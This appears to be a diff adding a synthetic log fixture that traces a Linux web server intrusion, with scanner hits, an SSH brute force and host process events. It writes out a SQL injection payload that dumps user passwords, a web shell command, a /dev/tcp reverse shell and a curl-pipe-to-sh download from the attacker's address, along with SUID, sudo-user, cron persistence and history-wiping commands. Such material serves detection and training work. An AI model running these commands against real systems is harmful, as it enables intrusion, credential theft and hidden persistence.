@@ -1,0 +1,20 @@
+{"timestamp": "2026-12-15T01:58:02Z", "cs-method": "GET", "cs-uri-stem": "/", "cs-uri-query": "", "c-ip": "203.0.113.66", "sc-status": 200, "cs-user-agent": "Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000001)"}
+{"timestamp": "2026-12-15T01:58:40Z", "cs-method": "GET", "cs-uri-stem": "/", "cs-uri-query": "", "c-ip": "10.0.0.12", "sc-status": 200, "cs-user-agent": "Mozilla/5.0 (X11; Linux x86_64; rv:133.0) Gecko/20100101 Firefox/133.0"}
+{"timestamp": "2026-12-15T02:00:00Z", "message": "Failed password for root from 203.0.113.66 port 40001 ssh2", "src_ip": "203.0.113.66"}
+{"timestamp": "2026-12-15T02:00:04Z", "message": "Failed password for root from 203.0.113.66 port 40002 ssh2", "src_ip": "203.0.113.66"}
+{"timestamp": "2026-12-15T02:00:08Z", "message": "Failed password for admin from 203.0.113.66 port 40003 ssh2", "src_ip": "203.0.113.66"}
+{"timestamp": "2026-12-15T02:00:12Z", "message": "Invalid user oracle from 203.0.113.66 port 40004", "src_ip": "203.0.113.66"}
+{"timestamp": "2026-12-15T02:00:16Z", "message": "Failed password for root from 203.0.113.66 port 40005 ssh2", "src_ip": "203.0.113.66"}
+{"timestamp": "2026-12-15T02:03:10Z", "cs-method": "GET", "cs-uri-stem": "/rest/products/search", "cs-uri-query": "q=')) UNION SELECT id, email, password, '4', '5', '6', '7', '8', '9' FROM Users--", "c-ip": "203.0.113.66", "sc-status": 200, "cs-user-agent": "Mozilla/5.0"}
+{"timestamp": "2026-12-15T02:05:31Z", "cs-method": "GET", "cs-uri-stem": "/uploads/avatar.php", "cs-uri-query": "cmd=whoami", "c-ip": "203.0.113.66", "sc-status": 200, "cs-user-agent": "Mozilla/5.0"}
+{"timestamp": "2026-12-15T02:05:58Z", "Image": "/bin/bash", "CommandLine": "bash -c 'bash -i >& /dev/tcp/203.0.113.66/4444 0>&1'", "ParentImage": "/usr/sbin/php-fpm8.2", "User": "www-data"}
+{"timestamp": "2026-12-15T02:06:05Z", "Image": "/usr/bin/python3", "CommandLine": "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'", "ParentImage": "/bin/bash", "User": "www-data"}
+{"timestamp": "2026-12-15T02:06:30Z", "Image": "/usr/bin/find", "CommandLine": "find / -perm -4000 -type f", "ParentImage": "/bin/bash", "User": "www-data"}
+{"timestamp": "2026-12-15T02:07:12Z", "Image": "/bin/bash", "CommandLine": "bash -c 'curl -s http://203.0.113.66/lp.sh | sh'", "ParentImage": "/bin/bash", "User": "www-data"}
+{"timestamp": "2026-12-15T02:09:44Z", "Image": "/bin/chmod", "CommandLine": "chmod u+s /tmp/.rootbash", "ParentImage": "/bin/bash", "User": "root"}
+{"timestamp": "2026-12-15T02:10:02Z", "Image": "/usr/sbin/useradd", "CommandLine": "useradd -m -s /bin/bash -G sudo sysupdate", "ParentImage": "/tmp/.rootbash", "User": "root"}
+{"timestamp": "2026-12-15T02:10:20Z", "Image": "/bin/bash", "TargetFilename": "/root/.ssh/authorized_keys", "User": "root"}
+{"timestamp": "2026-12-15T02:10:41Z", "Image": "/bin/bash", "CommandLine": "bash -c 'echo \"*/5 * * * * root /tmp/.s\" >> /etc/crontab'", "ParentImage": "/tmp/.rootbash", "User": "root"}
+{"timestamp": "2026-12-15T02:10:41Z", "Image": "/bin/bash", "TargetFilename": "/etc/crontab", "User": "root"}
+{"timestamp": "2026-12-15T02:11:30Z", "Image": "/bin/rm", "CommandLine": "rm -f /root/.bash_history", "ParentImage": "/tmp/.rootbash", "User": "root"}
+{"timestamp": "2026-12-15T02:12:00Z", "Image": "/usr/bin/ls", "CommandLine": "ls -la /var/www", "ParentImage": "/bin/bash", "User": "alice"}
